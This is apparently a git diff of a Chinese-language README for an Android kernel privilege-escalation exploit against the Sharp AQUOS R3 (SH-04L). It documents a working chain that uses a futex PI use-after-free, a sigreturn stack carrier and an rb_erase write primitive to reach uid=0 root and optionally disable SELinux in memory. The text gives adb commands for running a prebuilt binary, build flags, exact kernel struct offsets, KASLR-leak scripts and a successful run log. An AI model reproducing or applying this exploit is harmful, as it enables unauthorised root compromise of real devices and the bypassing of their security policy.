@@ -2,7 +2,7 @@
 
 # 🔓 Sharp R3 SH-04L 提权方案
 
-**AQUOS R3 (SH-04L) 无 root 内核提权研究 · CVE-2022-25664 + CVE-2026-43499**
+**AQUOS R3 (SH-04L) 无 root 内核提权研究 · CVE-2026-43499（+ CVE-2022-25664 泄漏）**
 
 <br/>
 
@@ -15,7 +15,8 @@
 
 <br/>
 
-![leak](https://img.shields.io/badge/KASLR%20leak-✅%20verified-3DDC84)
+![leak](https://img.shields.io/badge/KASLR%20slide-✅%20verified-3DDC84)
+![carrier](https://img.shields.io/badge/stack%20carrier-✅%20sigreturn-3DDC84)
 ![write](https://img.shields.io/badge/write%20primitive-✅%20rb__erase-3DDC84)
 ![root](https://img.shields.io/badge/root-✅%20achieved%20(uid%3D0)-3DDC84)
 
@@ -23,131 +24,89 @@
 
 ---
 
-> [!NOTE]
-> **状态更新（2026-12-29）：已打通，真机拿到 `uid=0` root。**
->
-> 新链条见 **[docs/11-lsp-chain.md](docs/11-lsp-chain.md)**（代码 `exploit/src/core/lsp.c`，入口 `--lsp`，
-> 二进制 `bin/lsp_gl_arm64`）：
->
-> ```
-> FUTEX_CMP_REQUEUE_PI -EDEADLK → 悬空 pi_blocked_on
->   → B 线程 sys_rt_sigreturn 把 0x200B vregs 拷到内核栈 T-0x280（盖住 rt_waiter @ T-0x190）
->   → sched_setattr(B) → rt_mutex_adjust_prio_chain [7] rt_mutex_dequeue → rb_erase
->   → *(ashmem_misc.fops) = holder select 栈上的 fake file_operations 表
->   → configfs 任意读写 → 改 cred → uid=0
-> ```
->
-> 该链**不依赖 KernelSnitch / 不需要内核页**，用 sigreturn 载体一次性解决「载体够不到
-> waiter」与「[550] 需要 fake_task」两个卡点（详见文档 §1、§4）。
-> 仍待完成：SELinux 域仍为 `u:r:shell:s0`、root 为单进程凭据级（重启恢复）、持久化/su 未做。
+## ✅ 当前状态（2026-12-29）
 
----
+**链路已打通，真机拿到 `uid=0` root。**
 
-> [!WARNING]
-> **以下为 2026-12-14 的旧链状态（保留作历史记录）。**
-> KASLR 泄漏、符号表、栈几何、`sendmsg` 栈载体**全部验证可用**。
-> 页获取障碍已解决：KernelSnitch 从「命中率 2.3%」修到「命中率 99%」实测数据：「3/3 成功、`attempt=1`」，
-> 见 [docs/05-kernelsnitch-fix.md](docs/05-kernelsnitch-fix.md)。
->
-> 写原语的"三堵墙"已被推翻：CVE-2026-43499 的真名是
-> **`rtmutex: Use waiter::task instead of current in remove_waiter()`**，
-> `pi_blocked_on` 会被**故意留成悬空指针**（UAF），正好指向发起
-> `futex_requeue()` 那个线程的栈 —— 而那块栈正是 `sendmsg` 能覆盖的位置。
-> 见 [docs/06-ghostlock-mechanism.md](docs/06-ghostlock-mechanism.md)。
-
----
-
-## 🎯 一句话看板
-
-| | |
-|:--|:--|
-| 🧩 **目标** | 无 root 条件下提权 → SELinux Permissive |
-| 🧨 **入口 A** | CVE-2022-25664（kgsl fence 泄漏）→ **KASLR bypass** |
-| 🧨 **入口 B** | CVE-2026-43499（futex PI `rt_mutex_waiter` UAF）→ 写原语 |
-| 🏁 **写原语** | `rb_erase` 把受控值写入任意内核地址 |
-| 🚧 **卡点** | 只差一步：`FUTEX_CMP_REQUEUE_PI` 制造 `pi_blocked_on` 悬空 UAF |
-| 🔑 **最新结论** | 漏洞真名是 `remove_waiter()` 用错 `current`；`pi_blocked_on` 会留下悬空指针，与 `sendmsg` 栈覆盖天然契合 |
-
----
-
-## 📈 进度总览
+- 新链：**[docs/11-lsp-chain.md](docs/11-lsp-chain.md)** · 代码 `exploit/src/core/lsp.c` · 入口 `--lsp`
+- 二进制：`bin/lsp_gl_arm64`
+- 一次成功运行的关键实测（日志全文见 docs/11 §7）：
 
 ```
-数据准备   ▰▰▰▰▰▰▰▰▰▰ 100%  符号表 / slide / 栈几何 / 结构体偏移
-栈载体     ▰▰▰▰▰▰▰▰▰▰ 100%  sendmsg 不崩，consumer 触发成功
-页内载体   ▰▰▰▰▰▰▰▰▰▰ 100%  KernelSnitch 修复后 attempt=1 稳定拿到页
-写原语     ░░░░░░░░░░   0%  需换触发路径（msg_msg）
-提权       ░░░░░░░░░░   0%
+[*] lsp: gate owner(tid=3637)=1 waiter(tid=3636)=1
+[*] lsp: CMP_REQUEUE_PI ret=-1 errno=35                 ← -EDEADLK，pi_blocked_on 悬空 UAF
+[*] lsp: sched_setattr(B,tid=3636,nice=19) ret=0 errno=0
+[*] lsp: probe ashmem_misc.fops=0xffffff801d5fbcb0 (holder=0xffffff801d5fbcb0)  ← 写原语落地
+[+] lsp: ashmem_misc.fops restored to 0xffffff941f416308 (window closed)
+[*] lsp: cred uid=0 euid=0 (readback)
+[+] lsp: ROOT reached (uid=0 euid=0)
+# uid=0(root) gid=0(root) ... context=u:r:shell:s0
 ```
 
-| 模块 | 状态 | 关键数据 |
-|:--|:--:|:--|
-| 内核符号表 | ✅ | 125,751 符号 @ `0xffffff8008080000` |
-| KASLR slide | ✅ | 6/6 次开机 2MB 对齐 |
-| 结构体偏移 | ✅ | `task_struct` / `cred` / `rt_mutex_waiter` |
-| 内核栈几何 | ✅ | `T == sp`，`address=T-0x168`，`waiter=T-0x190` |
-| `sendmsg` 栈写 | ✅ | 完整执行不崩 |
-| futex 触发 | ✅ | `sched_setattr ret=0` |
-| 页内 fake_task | ✅ | `prepare_kernel_page ok attempt=1` |
-| `mm_struct` 泄漏 | ✅ | 3/3 成功，`order=3 stride=0x380` |
-| `rb_erase` 写原语 | ⬜ | — |
-| SELinux → 0 | ⬜ | — |
-| cred 提权 | ⬜ | — |
+**尚未完成（有意为之的边界）**
+
+- root 是**单进程凭据级**（改目标进程 `cred`，重启即恢复），未做持久化 / `su`。
+- SELinux 仍 `enforcing=1`，进程 domain 仍 `u:r:shell:s0`（对 `/system` 写入、装 su 仍会被拦）。
+  可用 `LSPRIV_PERMISSIVE=1` 在内存里把 `selinux_state.enforcing` 写 0（重启恢复）。
 
 ---
 
-## 🚀 完整利用：怎么跑
+## 🧩 新链一览（已打通）
 
-### ✅ 新链（已打通，推荐）
+```
+FUTEX_CMP_REQUEUE_PI → -EDEADLK，B 线程 pi_blocked_on 悬空在 B 栈 T-0x190
+  → B: sys_rt_sigreturn 把 0x200B vregs 拷贝到内核栈 T-0x280（盖住 rt_waiter）
+  → 主线程 sched_setattr(B) → rt_mutex_adjust_prio_chain
+      [7] rt_mutex_dequeue → rb_erase（case1）：*(ashmem_misc.fops) = holder 栈表地址
+  → ashmem fd 走 configfs 函数指针 → 任意内核读/写
+  → 遍历 init_task.tasks 找到自己 cred，uid..fsgid 清零 + cap 填满 → uid=0
+```
+
+| # | 环节 | 实现要点 | 实测 |
+|--:|:--|:--|:--:|
+| 1 | KASLR | `fit_slide_self()`，perf 锚点 `el0_svc+0x14`（`0x3c94`） | ✅ |
+| 2 | 触发 | 三方 futex + `FUTEX_CMP_REQUEUE_PI` → `errno=35` | ✅ |
+| 3 | 载体 | `sys_rt_sigreturn` 0x200B vregs 拷贝到 `T-0x280` | ✅ |
+| 4 | payload | `fake rt_mutex` @ vregs+0x00 / `fake top waiter` @ +0x20 / `rt_waiter` @ +0xF0 | ✅ |
+| 5 | 写原语 | `[7] rt_mutex_dequeue → rb_erase`，`*(target) = H` | ✅ |
+| 6 | 目标 | `*(ashmem_misc.fops) = holder 栈上 fake fops 表` | ✅ |
+| 7 | 任意读写 | ashmem fd → `configfs_read_file` / `configfs_write_bin_file` | ✅ |
+| 8 | 提权 | `init_task.tasks` → `cred`：uid..fsgid=0、cap×3 填满 | ✅ |
+
+**为什么换掉旧链**：旧链要用 KernelSnitch 泄漏页、在页里造 `fake_task` 过 `rtmutex.c:550`
+检查，而且 `pselect` 载体与 `rt_waiter` 零重叠。新链把三个 fake 对象全部放进 B 线程自己的
+内核栈（sigreturn 载体），且 `sched_setattr` 路径 `orig_waiter=NULL` 直接跳过 `[550]`，
+**不再依赖 KernelSnitch / 内核页**。细节与推导见 [docs/11-lsp-chain.md](docs/11-lsp-chain.md)。
+
+---
+
+## 🚀 怎么跑
 
 ```bash
 adb push bin/lsp_gl_arm64 /data/local/tmp/lsp_gl
 adb shell chmod 755 /data/local/tmp/lsp_gl
 
-# 完整链路：uid=0 后退出
+# 1) 完整链路：拿到 uid=0 后正常退出（退出码 0，无残留进程）
 adb shell 'cd /data/local/tmp && ./lsp_gl --lsp'
 
-# root 后直接给 root shell
+# 2) root 后直接给 root shell
 adb shell 'cd /data/local/tmp && printf "id\ngetenforce\nexit\n" | LSP_EXEC_SHELL=1 ./lsp_gl --lsp'
 
-# 关 SELinux（仅内存态，重启恢复）
+# 3) 顺便把 SELinux 关了（只写内存，重启恢复）
 adb shell 'cd /data/local/tmp && LSPRIV_PERMISSIVE=1 ./lsp_gl --lsp'
 ```
 
-| 文件 | 内容 |
+环境变量：
+
+| 变量 | 说明 |
 |---|---|
-| **`bin/lsp_gl_arm64`** | 新链编译产物（160 KB），真机验证通过 |
-| `exploit/src/core/lsp.c` | 新链全部逻辑（holder / sigreturn 载体 / 三角 futex / 写原语 / fops 窗口 / root） |
-| **`docs/11-lsp-chain.md`** | 新链完整技术文档：偏移、payload 布局、写形状、**调试方法与踩坑清单** |
-
-环境变量：`LSP_HOLDER_ONLY=1`（只测 holder）、`LSP_SPIN_TEST=1` / `LSP_CRASH_TEST=1`（载体探针）、
-`LSP_EXEC_SHELL=1`、`LSPRIV_PERMISSIVE=1`、`LSPRIV_TARGET_PID=<pid>`。
-
-### 🕰 旧链（2026-12-14，保留作记录，未打通第 12 环）
-
-### 文件
-
-| 路径 | 内容 |
-|---|---|
-| **`bin/ghostlock_arm64`** | **编译好的 aarch64 可执行文件**（152 KB），直接可推设备运行 |
-| `exploit/src/` | 完整源码（24 个文件，含 KernelSnitch 修复、pselect 载体、零写形状） |
-| `docs/06-ghostlock-mechanism.md` | 14 节完整技术档案：机制、每一次实测、被推翻的假设 |
-| `docs/05-kernelsnitch-fix.md` | KernelSnitch 修复记录（8 个 bug） |
-| `tools/find_kallsyms.py` | 从裸 `Image` 手工解析 kallsyms |
-| `leak/` | CVE-2022-25664 泄漏工具 |
-
-### 运行
-
-```bash
-adb push bin/ghostlock_arm64 /data/local/tmp/
-adb shell chmod 755 /data/local/tmp/ghostlock_arm64
-
-# 只验证 mm_struct 泄漏（安全，不触发 PI、不写内核）
-adb shell 'cd /data/local/tmp && ./ghostlock_arm64 --leak-only'
-
-# 完整 exploit
-adb shell 'cd /data/local/tmp && IMAGE_DELTA=-0x800 PSELECT_SHIFT=-6 ./ghostlock_arm64'
-```
+| `LSP_HOLDER_ONLY=1` | 只起 holder 并泄漏栈表地址，不触发、不写内核（安全，可反复跑） |
+| `LSP_SPIN_TEST=1` | fake `wait_lock` 置忙，触发后链在 `[5]` 自旋 —— 证明 payload 落栈 |
+| `LSP_CRASH_TEST=1` | `W->lock` 改坏地址，触发即 panic —— 证明链读到了 payload |
+| `LSP_EXEC_SHELL=1` | root 后 fork+exec `/system/bin/sh` |
+| `LSPRIV_PERMISSIVE=1` | 同时把 `selinux_state.enforcing` 写 0 |
+| `LSPRIV_TARGET_PID=<pid>` | 改指定进程的 cred（默认自身） |
+| `IMAGE_DELTA` | 默认 `-0x800`（kgsl 换算用；`--lsp` 的符号地址是 `kbase + off`，不叠加） |
 
 ### 自己编译
 
@@ -157,329 +116,165 @@ CC=~/android-ndk/android-ndk-r25c/toolchains/llvm/prebuilt/linux-x86_64/bin/aarc
 $CC -O2 -w -Isrc/core -Isrc/devices \
   -DTARGET_CONFIG_H=\"sh04l/target.h\" -DUSE_SENDMSG_CARRIER=1 \
   -fPIE -pie -pthread \
-  src/core/main.c src/core/util.c src/core/slide.c src/core/fops.c \
-  src/core/pipe_physrw.c src/core/root.c src/core/miniadb.c \
-  src/core/umh_root.c src/core/sendmsg_carrier.c \
-  src/core/kstack.c src/core/slide_kgsl.c src/core/ghostlock_uaf.c \
-  -o ghostlock
+  src/core/main.c src/core/util.c src/core/slide.c src/core/slide_kgsl.c \
+  src/core/fops.c src/core/pipe_physrw.c src/core/root.c src/core/miniadb.c \
+  src/core/umh_root.c src/core/sendmsg_carrier.c src/core/kstack.c \
+  src/core/ghostlock_uaf.c src/core/lsp.c \
+  -llog -o lsp_gl
 ```
 
-### 利用链的 12 个环节
+> 在 `exploit/` 目录下执行。`lsp.c` 必须列进源文件；`-llog` 只给 watchdog 用（可选但建议）。
 
-| # | 环节 | 实现 | 状态 |
-|--:|:--|:--|:--:|
-| 1 | KASLR slide | `fit_slide_self()`，锚点 `el0_svc+0x14`（`0x3c94`） | ✅ |
-| 2 | `mm_struct` 泄漏 | KernelSnitch，窗口 256 GiB、步长 `0x380`、`order=3` | ✅ |
-| 3 | 页地址 | `slab_base = mm & ~0x7fff` | ✅ |
-| 4 | 页内容 | `prepare_skb_payload()` 填 `fake_lock`/`fake_task`/`fake_w0` | ✅ |
-| 5 | 死锁三角 | waiter 持 `f_pi_chain` / owner 持 `f_pi_target` 并阻塞 / waiter 等 `f_wait` | ✅ |
-| 6 | 双方阻塞确认 | 轮询 `/proc/self/task/<tid>/stat` 到 `S` | ✅ |
-| 7 | `-EDEADLK` | `FUTEX_CMP_REQUEUE_PI` → `ret=-1 errno=35` | ✅ |
-| 8 | 悬空指针 | `remove_waiter` 清错 `current`；`ret≠0` 跳过 `unqueue_me_pi` | ✅ |
-| 9 | 载体定位 | `waiter = T-0x190`（`do_futex` 帧底 sp = `T-0x260`，`waiter = sp2+0xd0`） | ✅ |
-| 10 | 栈覆盖 | `pselect`(`nfds=320`) 只覆盖 `[T-0x210, T-0x198)`，与 waiter `[T-0x190,T-0x140)` 零重叠 | ⚠️ 调用链通，未命中 |
-| 11 | 链触发 | `sched_setattr(waiter_tid)` → `ret=0` | ✅ |
-| 12 | **`rb_erase` 写** | **未触发**（判定方法与实测见下方「复核结论」） | ❌ |
+---
 
-**1~11 全部实测通过并记录在案，第 12 环是当前唯一的缺口。**
+## 📌 关键数据（SH-04L / 4.14.190-perf #5）
 
-### 复核结论（2026-12-14，真机 + 源码重建）
+镜像 `_text = 0xffffff8008080000`；`--lsp` 的符号地址 = `kaslr_base + off`（**不叠加** `image_delta`）。
 
-> 汇总表：[`audit/CONFIRMED-DATA.md`](audit/CONFIRMED-DATA.md)（已验证 / 未验证 / 已证伪）
-
-> 完整证据：[`audit/AUDIT-GhostLock-SH04L.md`](audit/AUDIT-GhostLock-SH04L.md)、[`audit/README.md`](audit/README.md)
-
-| 结论 | 依据 |
-|:--|:--|
-| `waiter = T-0x190` 定案 | clang 9.0.8 / 10.0.6 + `kars_defconfig` 两份重建 + 808SH `kernel.elf`，三方一致 |
-| 悬空 `pi_blocked_on` 真实存在 | 真机对照：不画栈、只交替 nice 打 `sched_setattr` ⇒ 内核 panic |
-| `[550]` 不适用 `sched_setattr` 路径 | 反汇编：`orig_waiter=NULL` ⇒ `cbz x27` 跳过 `task_has_pi_waiters`/`task_top_pi_waiter` |
-| 固定 nice 的 `sched_setattr` 空转 | `__sched_setscheduler()` policy+nice 未变时直接 `return 0`，到不了 `rt_mutex_adjust_pi` |
-| `pselect` 够不到 waiter | 120 B 可控区 `[T-0x210,T-0x198)`，waiter 在 `[T-0x190,T-0x140)` |
-| `KernelSnitch` 只能泄 `current->mm` | `futex_hash(用户地址, mm)` 中唯一内核变量是 `mm` |
-| `futex_wake()` 不能唤醒待 requeue 的 waiter | 见到 `q->rt_waiter` 直接 `ret=-EINVAL` |
-| `waiter_compact` 应为 1 | 4.14 waiter 是 0x50：`task@0x30/lock@0x38/prio@0x40`，对应 `words_compact` |
-| `enforcing` 在 `selinux_state+1` | `struct selinux_state{bool disabled; bool enforcing;}` + `DEVELOP=y` |
-
-
-### 关键常量（改代码时最容易踩的）
-
-| 项 | 值 | 说明 |
+| 项 | 值 | 备注 |
 |:--|:--|:--|
-| `SH04L_IMAGE_DELTA` | `-0x800` | 808SH 与 SH-04L 的符号差 |
-| `MM_STRUCT_SZ` | `0x380` | `ALIGN(0x370, L1_CACHE_BYTES=128)` |
-| KernelSnitch 窗口 | 256 GiB | `memstart` 随机化可达 250 GiB |
-| `rt_waiter` 偏移 | `T-0x190` | `do_futex` 帧底 sp = `T-0x260`，`waiter = sp2+0xd0` |
-| `PSELECT_SHIFT` | `-6` | 仅改 pselect 的 word 落点；pselect 够不到 waiter，见 `docs/03-pselect-cannot-reach-waiter.md` |
-| `rt_mutex_waiter` 布局 | `tree_entry 0x00 / pi_tree 0x18 / task 0x30 / lock 0x38 / prio 0x40` | |
+| `rt_waiter`（`do_futex` 栈上） | `T - 0x190` | `sys_futex` 帧 0x70 + `do_futex` 帧 0x1f0 |
+| sigreturn vregs 拷贝目标 | `T - 0x280`（0x200 B） | 所以 waiter 在 vregs 缓冲 **+0xF0** |
+| payload：P / L / W | `vregs+0x00` / `+0x20` / `+0xF0` | fake `rt_mutex` / fake top waiter / 真 waiter |
+| `rt_mutex_waiter` 布局 | `tree_entry@0x00 / pi_tree@0x18 / task@0x30 / lock@0x38 / prio@0x40` | 0x50 字节 |
+| holder 表（`stack_fds`） | `do_select` 体内 `sp + 0x3b0` | `nfds=320` 走栈路径（6×40=240 B） |
+| `file_operations` 槽 | read@0x10 write@0x18 ioctl@0x48 compat@0x50 mmap@0x58 open@0x60 flush@0x68 release@0x70 | open/release 在 holder 表里补齐 |
+| `configfs_buffer` | page@0x10 mutex@0x20 needs_read_fill@0x40 bin_buffer@0x48 size@0x50 cb_max@0x54 | `target.h` 已按实测修正 |
+| `ashmem_misc.fops` | `off 0x26e1108` | 写目标（`ashmem_misc + 0x10`） |
+| `ashmem_fops` | 链接期 `0x1796b08`，运行时 **-0x800** | 用字段指纹扫描定位后还原 |
+| `init_task` | `0x259cb80` | `tasks@+0x550` |
+| `task_struct` | `cred@0x800` `real_cred@0x7f8` `pid@0x650` `tgid@0x654` `comm@0x808` | |
+| `cred` | `uid@0x04`（uid..fsgid 32 B） `cap_permitted@0x30` `cap_effective@0x38` `cap_bset@0x40` | |
+| `selinux_state.enforcing` | `0x2822308 + 1` | 8 字节零写可覆盖 |
 
-
----
-
-## 🧠 整体思路
-
-```mermaid
-flowchart TD
-    A["CVE-2022-25664<br/>kgsl fence 泄漏"] --> B["拿到 kgsl_syncsource_fence_ops<br/>运行时地址"]
-    B --> C["slide = leaked - (base+0x172a298) + 0x800<br/>必须 2MB 对齐"]
-    C --> D["所有符号地址 = SH04L_SYM(off) + slide"]
-    
-    E["CVE-2026-43499<br/>futex PI UAF"] --> F["WAIT_REQUEUE_PI<br/>栈上留下 rt_mutex_waiter"]
-    F --> G["sendmsg address[] 覆盖<br/>waiter->task / lock / prio"]
-    G --> H["sched_setattr 触发<br/>rt_mutex_adjust_prio_chain"]
-    H --> I{"p->pi_blocked_on<br/>是否非空？"}
-    I -->|否| J["链未启动<br/>ret=0 但无写"]
-    I -->|是| N{"requeue 是否保持 true？"}
-    N -->|否| J
-    N -->|是| K["[11] rb_erase<br/>任意地址写"]
-    K --> L["selinux_enforcing = 0"]
-    L --> M["cred = init_cred"]
-    
-    style A fill:#3DDC84,color:#000
-    style C fill:#3DDC84,color:#000
-    style J fill:#EA4335,color:#fff
-    style K fill:#FBBC04,color:#000
-```
-
-### 两个 CVE 的分工
-
-| CVE | 作用 | 状态 |
-|---|---|---|
-| **CVE-2022-25664** | 只读泄漏，给 KASLR slide | ✅ 完全可用 |
-| **CVE-2026-43499** | futex PI UAF，给任意写 | 🚧 卡在触发路径 |
+完整偏移来源（反汇编哪个函数、怎么验的）与调试方法见 **[docs/11-lsp-chain.md](docs/11-lsp-chain.md)** §3、§4。
 
 ---
 
-## ✅ 可以复现的内容
+## 🧠 调试方法（摘要）
 
-### 1. KASLR slide（完全可用）
+新链能跑通，靠的不是试错次数，而是「把每个未知压成可判定的实验」：
+
+1. **先离线反汇编定几何**：`T-0x280`（sigreturn 拷贝）、`T-0x190`（waiter）、`configfs_buffer`
+   字段、`do_select` 帧大小、`rt_mutex_adjust_prio_chain` 每个分支 —— 全部在 `kernel.elf`
+   + 内核源码里读完再上机。
+2. **每个未知配一个开关**：`LSP_HOLDER_ONLY`（栈表地址）、`LSP_SPIN_TEST`（payload 是否落栈）、
+   `LSP_CRASH_TEST`（链是否读到 payload）、watchdog + perf（卡在哪一行）。
+3. **几个反直觉但决定成败的点**：
+   - B 在 `sigreturn` 后**不能有任何 syscall**（一次 `write` 就把栈上 payload 冲掉）；
+   - 触发前主线程先备好 perf/watchdog，再纯用户态忙等 `phase==2`，紧接着 `sched_setattr`；
+   - holder 采样只取 `do_select` **函数体内**的 `sp`（序言/尾声会算到栈外）；
+   - 退出前必须**先 `close` 那个 f_op 指向 holder 栈的 fd**，再停 holder（否则 `exit_files`
+     → `filp_close` 读已回收栈里的垃圾 `flush` → panic）；
+   - 多线程主进程**不能直接 `execl`**（卡 `de_thread` 的 D 态），要 fork 子进程再 exec。
+
+完整时间线（11 条「症状→假设→实验→结论」）见 docs/11 §4。
+
+---
+
+## 🕰 旧链（2026-12-14，保留作历史）
+
+旧链走 `--shell`（`main.c` 默认模式），12 环里前 11 环通了，卡在第 12 环「`rb_erase` 写」：
+
+| # | 环节 | 状态 |
+|--:|:--|:--:|
+| 1 | KASLR slide | ✅ |
+| 2 | `mm_struct` 泄漏（KernelSnitch，256 GiB / 步长 0x380 / order=3） | ✅ |
+| 3 | 页地址 `slab_base = mm & ~0x7fff` | ✅ |
+| 4 | 页内 `fake_lock` / `fake_task` / `fake_w0` | ✅ |
+| 5 | 死锁三角 | ✅ |
+| 6 | 双方阻塞确认 | ✅ |
+| 7 | `-EDEADLK` | ✅ |
+| 8 | 悬空指针 | ✅ |
+| 9 | 载体定位 | ✅ |
+| 10 | `pselect` 栈覆盖 —— 与 waiter 零重叠 | ⚠️ 落不到 |
+| 11 | 链触发 `sched_setattr` | ✅ |
+| 12 | `rb_erase` 写 | ❌ 需内核页 + `fake_task`，已被新链取代 |
+
+相关文档（保留作参考）：
+
+- [docs/03-full-handoff.md](docs/03-full-handoff.md) —— 31 节完整档案（旧链所有实验与排除的假设）
+- [docs/03-pselect-cannot-reach-waiter.md](docs/03-pselect-cannot-reach-waiter.md) —— 为什么 pselect 够不到 waiter
+- [docs/05-kernelsnitch-fix.md](docs/05-kernelsnitch-fix.md) —— KernelSnitch 8 个 bug 修复记录
+- [docs/06-ghostlock-mechanism.md](docs/06-ghostlock-mechanism.md) —— CVE-2026-43499 真实机制（`remove_waiter` 用错 `current`）
+- `audit/` —— 已验证/已证伪结论汇总（[audit/CONFIRMED-DATA.md](audit/CONFIRMED-DATA.md)）
+
+旧链运行方式（`bin/ghostlock_arm64`）：
 
 ```bash
-# 1) 取泄漏值
-adb shell 'cd /data/local/tmp && MAX_TRIES=30 ./kgslD'
+adb push bin/ghostlock_arm64 /data/local/tmp/ && adb shell chmod 755 /data/local/tmp/ghostlock_arm64
+adb shell 'cd /data/local/tmp && ./ghostlock_arm64 --leak-only'                        # 只泄漏，安全
+adb shell 'cd /data/local/tmp && IMAGE_DELTA=-0x800 PSELECT_SHIFT=-6 ./ghostlock_arm64'
+```
 
-# 2) 算 slide（必须满足 % 0x200000 == 0）
+---
+
+## 🧰 附：KASLR 泄漏（两条路）
+
+**A. perf 自拟合（新链用这条）**
+
+```bash
+./lsp_gl --lsp          # 内部 fit_slide_self(): 锚点 el0_svc+0x14 = 0x3c94
+# kbase = 采样 IP - 0x3c94 ; slide = kbase - 0xffffff8008080000
+```
+
+**B. kgsl fence 泄漏（CVE-2022-25664，独立工具）**
+
+```bash
+adb shell 'cd /data/local/tmp && MAX_TRIES=30 ./kgslD'
 python3 -c "
 leaked = 0xffffff9b0a3a9a98   # 换成实际输出
 slide  = leaked - (0xffffff8008080000 + 0x172a298) + 0x800
-print('slide = %#x  align=%s' % (slide, slide % 0x200000 == 0))
-"
+print('slide = %#x  align=%s' % (slide, slide % 0x200000 == 0))"
 ```
 
-**实测记录（6 次独立开机，全部 2MB 对齐）**
+6 次独立开机实测全部 2MB 对齐，推导见 [docs/01-kgsl-leak.md](docs/01-kgsl-leak.md)。
 
-| boot | 泄漏值 | slide |
-|---|---|---|
-| 1 | `ffffff981dda9a98` | `0x1814600000` |
-| 2 | `ffffff80845a9a98` | `0x7ae00000` |
-| 3 | `ffffff9f76fa9a98` | `0x1f6d800000` |
-| 4 | `ffffff964d7a9a98` | `0x1644000000` |
-| 5 | `ffffff9b0a3a9a98` | `0x1b00c00000` |
-| 6 | `ffffff980fba9a98` | `0x1806400000` |
-
-> **快捷方式**（不用等 kgsl）：
-> ```bash
-> ./gl04 --kstack-dump 2>&1 | grep -o "ip=0x[0-9a-f]*" | grep c94
-> # kbase = ip - 0x3c94 ; slide = kbase - 0xffffff8008080000
-> ```
-
-### 2. 符号表（完全可用）
-
-见 [tools/find_kallsyms.py](tools/find_kallsyms.py) —— 从裸 arm64 Image 手工解析 kallsyms，
-不依赖 `vmlinux-to-elf`。
-
-```bash
-python3 tools/find_kallsyms.py kernel_extract.bin --find-sym init_task
-```
-
-**四层验证（全部通过）**
-
-| 验证 | 结果 |
-|---|---|
-| offsets 表 125,751 值单调不减 | ✅ |
-| `linux_banner` | `"Linux version 4.14.190..."` ✅ |
-| `init_task+0x808` | `"swapper"` ✅ |
-| `init_cred` | `usage=4 uid=0 gid=0` ✅ |
-
-### 3. 内核栈几何（反汇编双重确认）
-
-```
-sys_sendmsg      sub sp, sp, #0x90
-___sys_sendmsg   sub sp, sp, #0x190 ; add x29, sp, #0x140
-                 sub x10, x29, #0x88 ; str x10, [x2]    ← address
-sys_futex        sub sp, sp, #0x70
-do_futex         sub sp, sp, #0x1f0 ; sub x2, x29, #0xc0 ← waiter
-```
-
-| 量 | 值 |
-|---|---|
-| `T` | 进入 `sys_*` 时的 sp（= `stack_base + 0x4000 - 0x140`） |
-| `address[]` | `T - 0x168` |
-| `waiter` | `T - 0x190` |
-| `waiter->task` | `T - 0x160` = `name[0x08]` |
-| `waiter->lock` | `T - 0x158` = `name[0x10]` |
-
----
-
-## 🚧 卡点详解
-
-### 为什么写不出来（三层原因）
-
-#### 第 1 层：[550] 早退
-
-`rtmutex.c:545`（4.14）与 `rtmutex.c:796`（6.12）**逐字相同**：
-
-```c
-if (top_waiter) {
-    if (!task_has_pi_waiters(task)) goto out_unlock_pi;
-    if (top_waiter != task_top_pi_waiter(task)) {
-        if (!detect_deadlock) goto out_unlock_pi;   // ← 这里退出
-        else requeue = false;
-    }
-}
-```
-
-`top_waiter` = `lock->waiters.rb_leftmost`（可控）
-`task_top_pi_waiter(task)` = `task->pi_waiters.rb_leftmost`（**不可控**）
-
-#### 第 2 层：owner 必须可控
-
-Kagerou 的解法（`util.c:640`）：
-
-```c
-put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
-      fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);   // w0 + 0x18
-put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08,
-      fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
-```
-
-因为 `rb_entry` 反推偏移不同：
-
-```
-top_waiter         = rb_entry(w0,        waiter, tree_entry=0x00) = w0
-task_top_pi_waiter = rb_entry(w0 + 0x18, waiter, pi_tree=0x18)    = w0
-→ 相等！
-```
-
-**所以 `owner` 必须是完全可控的 `fake_task`（约 0x8e0 字节）。**
-
-#### 第 3 层：拿不到页
-
-`fake_task` 需要一块「内容可控 + 地址已知」的内核内存。三条途径全失败：
-
-| 途径 | 结果 |
-|---|---|
-| **KernelSnitch**（futex hash 侧信道） | 修正 `MM_STRUCT_SZ`(0x370) 和窗口(6GiB) 后仍 24 次失败 |
-| **`/proc/self/pagemap`** | `present=1` 但 `pfn=0`（Android 清零） |
-| **kgsl 页** | IOVA，非内核线性映射页 |
+符号表解析工具：[tools/find_kallsyms.py](tools/find_kallsyms.py)（裸 arm64 Image 手工解析 kallsyms，不依赖 `vmlinux-to-elf`）。
 
 ---
 
 ## 📁 仓库结构
 
 ```
-Sharp_R3_SH_04L提权方案/
-├── README.md                       ← 本文件
+Sharp_R3_SH_04L-Root/
+├── README.md
+├── bin/
+│   ├── lsp_gl_arm64            ★ 新链产物（已打通 root）
+│   └── ghostlock_arm64           旧链产物
 ├── docs/
-│   ├── 01-kgsl-leak.md             ★ kgsl 泄漏完整推导 + 跨开机验证
-│   ├── 02-integration.md           ← 接入报告、7 个 bug 修法
-│   └── 03-full-handoff.md          ★ 31 节完整技术档案（最重要）
-├── leak/
-│   ├── slide_kgsl.c                ← slide 计算（含双锚点自检）
-│   └── src/                        ← kgsl 泄漏源码（adreno_kernel 等）
-├── exploit/                        ← GhostLock 移植（占位，见 docs/03）
-└── tools/
-    └── find_kallsyms.py            ← 裸 Image 手工解析 kallsyms
+│   ├── 11-lsp-chain.md         ★ 新链完整文档（偏移 / 布局 / 调试方法 / 踩坑）
+│   ├── README.md                  文档索引
+│   ├── 01..10-*.md                旧链研究档案（含 kgsl 泄漏、KernelSnitch、GhostLock 机制）
+├── exploit/
+│   ├── README.md                  构建与调试入口
+│   └── src/
+│       ├── core/
+│       │   ├── lsp.c           ★ 新链实现
+│       │   ├── main.c             模式入口（--lsp / --leak-only / --fit / --kstack-dump …）
+│       │   ├── util.c             页/payload/configfs 辅助
+│       │   ├── kstack.c           内核栈采样
+│       │   ├── slide_kgsl.c       kgsl 双锚点自检
+│       │   ├── sendmsg_carrier.c  旧链栈写载体
+│       │   ├── ghostlock_uaf.c    UAF 探针
+│       │   ├── root.c / umh_root.c / miniadb.c / pipe_physrw.c / fops.c
+│       │   └── kernelsnitch/      futex hash 侧信道（旧链）
+│       └── devices/
